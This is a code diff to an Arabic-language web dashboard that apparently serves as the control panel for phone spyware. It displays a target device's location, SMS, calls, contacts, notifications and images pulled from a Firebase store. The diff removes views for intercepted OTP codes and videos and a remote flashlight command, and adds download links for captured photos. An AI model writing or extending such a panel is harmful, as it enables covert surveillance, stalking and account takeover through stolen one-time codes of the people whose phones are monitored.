@@ -166,31 +166,6 @@
     .service-btn:hover { border-color: var(--primary); box-shadow: 0 8px 24px var(--glow); }
     .service-btn .btn-head { display: inline-flex; align-items: center; gap: 7px; transform: skewX(calc(var(--btn-skew) * -1)); }
 
-    /* Control Panel Drawer */
-    .control-panel-toggle {
-      width: 100%; margin-top: 10px; display: flex; align-items: center; justify-content: space-between; gap: 10px;
-      border: 1px solid var(--pill-border); border-radius: var(--btn-radius); padding: 13px 16px;
-      background: linear-gradient(135deg, var(--card-2), var(--input-bg));
-      color: var(--pill-text); font-size: 14.5px; font-weight: 900; cursor: pointer;
-    }
-    .control-panel-toggle:hover { border-color: var(--primary); box-shadow: 0 6px 20px var(--glow); }
-    .control-panel-drawer {
-      display: none; margin-top: 10px; padding: 12px; border-radius: 16px;
-      background: var(--input-bg); border: 1px solid var(--border);
-    }
-    .control-panel-drawer.open { display: block; animation: fadeSlideIn 0.2s ease both; }
-    .control-panel-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
-    .cmd-btn {
-      display: inline-flex; align-items: center; justify-content: center; gap: 7px;
-      border: 1px solid var(--pill-border); border-radius: var(--btn-radius); padding: 12px;
-      background: linear-gradient(135deg, var(--primary), var(--primary-2)); color: #0b0d12;
-      font-size: 13.5px; font-weight: 900; cursor: pointer; box-shadow: 0 0 14px var(--glow);
-    }
-    .cmd-btn.secondary {
-      background: linear-gradient(135deg, var(--card-2), var(--input-bg)); color: var(--text); box-shadow: none;
-    }
-    .cmd-status { margin-top: 8px; font-size: 12px; color: var(--pill-text); min-height: 16px; }
-
     .theme-modal-backdrop { display: none; position: fixed; inset: 0; z-index: 40; background: rgba(0, 0, 0, 0.8); backdrop-filter: blur(6px); align-items: flex-end; justify-content: center; padding: 14px; }
     .theme-modal-backdrop.open { display: flex; }
     .theme-modal { width: 100%; max-width: 540px; background: var(--card); border: 1px solid var(--border); border-radius: 22px; padding: 16px; }
@@ -234,8 +209,10 @@
     .data-box { background: var(--box-bg); border: 1px solid var(--border); border-radius: 14px; padding: 14px; margin-top: 10px; max-height: 60vh; overflow-y: auto; }
     pre { margin: 0; white-space: pre-wrap; overflow-wrap: anywhere; word-break: break-word; font-size: 13.5px; line-height: 1.65; }
     .media-gallery { display: grid; grid-template-columns: 1fr; gap: 12px; margin-top: 10px; }
-    .media-gallery img { width: 100%; border-radius: 12px; border: 1px solid var(--border); display: block; }
-    .media-gallery video { width: 100%; border-radius: 12px; border: 1px solid var(--border); background: #000; display: block; }
+    .media-card { background: var(--input-bg); border: 1px solid var(--border); border-radius: 12px; overflow: hidden; }
+    .media-card img { width: 100%; display: block; }
+    .media-footer { display: flex; align-items: center; justify-content: space-between; gap: 8px; padding: 10px 12px; background: var(--card-2); }
+    .media-label { font-size: 12.5px; color: var(--pill-text); font-weight: 700; }
     .status { margin-top: 10px; font-size: 12.5px; color: var(--pill-text); min-height: 18px; }
     .dev-profile { display: flex; align-items: center; gap: 14px; background: var(--input-bg); border: 1px solid var(--border); border-radius: 16px; padding: 14px; margin-bottom: 12px; }
     .avatar-wrap { width: 76px; height: 76px; border-radius: 50%; overflow: hidden; border: 2px solid var(--primary); background: var(--card-2); display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
@@ -320,7 +297,6 @@
     <symbol id="i-shield" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 2 4 6v6c0 5.5 3.4 9.7 8 11 4.6-1.3 8-5.5 8-11V6l-8-4z"/></symbol>
     <symbol id="i-bell" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M18 8a6 6 0 0 0-12 0c0 7-3 9-3 9h18s-3-2-3-9"/><path d="M13.73 21a2 2 0 0 1-3.46 0"/></symbol>
     <symbol id="i-image" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></symbol>
-    <symbol id="i-video" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="m16 13 5.223 3.482a.5.5 0 0 0 .777-.416V7.934a.5.5 0 0 0-.777-.416L16 11"/><rect x="2" y="6" width="14" height="12" rx="2"/></symbol>
     <symbol id="i-wallet" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="2" y="5" width="20" height="14" rx="3"/><path d="M16 12h6v4h-6a2 2 0 0 1 0-4z"/></symbol>
     <symbol id="i-copy" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></symbol>
     <symbol id="i-refresh" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 12a9 9 0 1 1-2.6-6.4"/><path d="M21 3v6h-6"/></symbol>
@@ -374,27 +350,12 @@
         <div class="services-grid">
           <button class="service-btn" data-key="location"><span class="btn-head"><svg class="ico"><use href="#i-pin"/></svg> Location</span></button>
           <button class="service-btn" data-key="sms"><span class="btn-head"><svg class="ico"><use href="#i-mail"/></svg> SMS</span></button>
-          <button class="service-btn" data-key="otp_sms"><span class="btn-head"><svg class="ico"><use href="#i-shield"/></svg> OTP SMS</span></button>
           <button class="service-btn" data-key="call"><span class="btn-head"><svg class="ico"><use href="#i-phone"/></svg> Call</span></button>
           <button class="service-btn" data-key="contact"><span class="btn-head"><svg class="ico"><use href="#i-book"/></svg> Contact</span></button>
           <button class="service-btn" data-key="info_phone"><span class="btn-head"><svg class="ico"><use href="#i-cpu"/></svg> Info Phone</span></button>
           <button class="service-btn" data-key="images"><span class="btn-head"><svg class="ico"><use href="#i-image"/></svg> Images</span></button>
-          <button class="service-btn" data-key="videos"><span class="btn-head"><svg class="ico"><use href="#i-video"/></svg> Videos</span></button>
           <button class="service-btn" data-key="check"><span class="btn-head"><svg class="ico"><use href="#i-shield"/></svg> Check</span></button>
           <button class="service-btn" data-key="notification"><span class="btn-head"><svg class="ico"><use href="#i-bell"/></svg> Notification</span></button>
-        </div>
-
-        <button class="control-panel-toggle" id="controlPanelToggle" type="button" aria-expanded="false">
-          <span style="display:inline-flex;align-items:center;gap:8px;"><svg class="ico"><use href="#i-bolt"/></svg> Control Panel</span>
-          <span id="controlPanelArrow">▼</span>
-        </button>
-
-        <div class="control-panel-drawer" id="controlPanelDrawer">
-          <div class="control-panel-grid">
-            <button class="cmd-btn" data-cmd="torch_on" type="button"><svg class="ico"><use href="#i-bolt"/></svg> تشغيل الفلاش</button>
-            <button class="cmd-btn secondary" data-cmd="torch_off" type="button"><svg class="ico"><use href="#i-bolt"/></svg> إيقاف الفلاش</button>
-          </div>
-          <div class="cmd-status" id="controlPanelStatus"></div>
         </div>
 
         <button class="dev-btn" id="openDevBtn"><svg class="ico"><use href="#i-crown"/></svg> معلومات المطور</button>
@@ -611,12 +572,10 @@
     const SERVICE_MAP = {
       location:     { label: "Location",     icon: "i-pin",    field: "tv1" },
       sms:          { label: "SMS",          icon: "i-mail",   field: "tv2" },
-      otp_sms:      { label: "OTP SMS",      icon: "i-shield", field: "tv8" },
       call:         { label: "Call",         icon: "i-phone",  field: "tv3" },
       contact:      { label: "Contact",      icon: "i-book",   field: "tv4" },
       info_phone:   { label: "Info Phone",   icon: "i-cpu",    field: "tv5" },
       images:       { label: "Images",       icon: "i-image",  field: "images" },
-      videos:       { label: "Videos",       icon: "i-video",  field: "videos" },
       check:        { label: "Check",        icon: "i-shield", field: null },
       notification: { label: "Notification", icon: "i-bell",   field: "tv6" },
     };
@@ -724,6 +683,12 @@
     function extractMediaList(raw) {
       if (!raw) return [];
       if (Array.isArray(raw)) return raw.map(String).map((s) => s.trim()).filter(Boolean);
+      if (typeof raw === "object") {
+        return Object.keys(raw)
+          .sort((a, b) => Number(a) - Number(b))
+          .map((k) => String(raw[k] || "").trim())
+          .filter((s) => /^https?:\/\//i.test(s) || /^data:image\//i.test(s));
+      }
       if (typeof raw === "string") {
         return raw.split(/[\n,]+/).map((s) => s.trim()).filter((s) => /^https?:\/\//i.test(s) || /^data:image\//i.test(s));
       }
@@ -751,82 +716,47 @@
         const txt = (rec?.tv6 && String(rec.tv6).trim()) || (rec?.tv7 && String(rec.tv7).trim()) || "— لا توجد إشعارات —";
         contentEl.textContent = String(txt).trim();
         noteEl.textContent = "الإشعارات الواردة";
-      } else if (key === "otp_sms") {
-        const txt = (rec?.tv8 && String(rec.tv8).trim()) || "— لا توجد رسائل OTP —";
-        contentEl.textContent = String(txt).trim();
-        noteEl.textContent = "رسائل OTP للشركات المحددة (tv8)";
       } else if (key === "images") {
         const urls = extractMediaList(rec?.images || rec?.tv6);
         if (urls.length) {
-          urls.forEach((u) => {
+          const safeId = (chatIdInput.value || "device").trim().replace(/[^a-zA-Z0-9_-]/g, "_");
+          urls.forEach((u, idx) => {
+            const card = document.createElement("div");
+            card.className = "media-card";
+
             const img = document.createElement("img");
             img.src = u;
-            img.alt = "صورة مرفوعة";
-            mediaEl.appendChild(img);
+            img.loading = "lazy";
+            img.alt = `صورة ${idx + 1}`;
+
+            const footer = document.createElement("div");
+            footer.className = "media-footer";
+
+            const label = document.createElement("span");
+            label.className = "media-label";
+            label.textContent = `صورة #${idx + 1}`;
+
+            const dl = document.createElement("a");
+            dl.className = "link-btn";
+            dl.href = u;
+            dl.download = `shadow_${safeId}_${idx + 1}.jpg`;
+            dl.textContent = "تحميل";
+
+            footer.append(label, dl);
+            card.append(img, footer);
+            mediaEl.appendChild(card);
           });
           contentEl.textContent = `تم عرض ${urls.length} صورة.`;
         } else {
           contentEl.textContent = "— لا توجد صور مرفوعة —";
         }
         noteEl.textContent = "آخر الصور المرفوعة من الجهاز";
-      } else if (key === "videos") {
-        const urls = extractMediaList(rec?.videos || rec?.tv7);
-        if (urls.length) {
-          urls.forEach((u) => {
-            const vid = document.createElement("video");
-            vid.src = u;
-            vid.controls = true;
-            vid.playsInline = true;
-            mediaEl.appendChild(vid);
-          });
-          contentEl.textContent = `تم عرض ${urls.length} فيديو.`;
-        } else {
-          contentEl.textContent = "— لا توجد فيديوهات مرفوعة —";
-        }
-        noteEl.textContent = "أحدث الفيديوهات المرفوعة من الجهاز";
       } else {
         const v = rec?.[cfg.field];
         contentEl.textContent = (v && String(v).trim()) ? String(v).trim() : "— فارغ —";
         noteEl.textContent = "";
       }
     }
-
-    async function sendControlCommand(serviceName) {
-      const keyVal = (chatIdInput.value || "").trim();
-      const cmdStatus = document.getElementById("controlPanelStatus");
-      if (!keyVal) {
-        cmdStatus.textContent = "أدخل Chat ID أو الكود أولاً.";
-        return;
-      }
-      cmdStatus.textContent = `جاري إرسال الأمر (${serviceName})...`;
-      const encoded = encodeURIComponent(keyVal);
-      const basePath = /^SHD-/i.test(keyVal) ? "submissions_by_code" : "submissions";
-      const url = `${FIREBASE_DB_URL}/${basePath}/${encoded}/requests.json`;
-      try {
-        const res = await fetch(url, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ service: serviceName, ts: Date.now() }),
-        });
-        if (!res.ok) throw new Error(`HTTP ${res.status}`);
-        cmdStatus.textContent = serviceName === "torch_on" ? "تم إرسال أمر تشغيل الفلاش ✅" : "تم إرسال أمر إيقاف الفلاش ✅";
-      } catch (e) {
-        cmdStatus.textContent = `تعذر إرسال الأمر (${e.message || "تحقق من الصلاحيات"}).`;
-      }
-    }
-
-    const panelToggle = document.getElementById("controlPanelToggle");
-    const panelDrawer = document.getElementById("controlPanelDrawer");
-    const panelArrow = document.getElementById("controlPanelArrow");
-    panelToggle.addEventListener("click", () => {
-      const isOpen = panelDrawer.classList.toggle("open");
-      panelToggle.setAttribute("aria-expanded", String(isOpen));
-      panelArrow.textContent = isOpen ? "▲" : "▼";
-    });
-
-    document.querySelectorAll(".cmd-btn[data-cmd]").forEach((btn) => {
-      btn.addEventListener("click", () => sendControlCommand(btn.dataset.cmd));
-    });
 
     async function copyText(text, label, targetStatusId = "supportStatus") {
       const el = document.getElementById(targetStatusId);
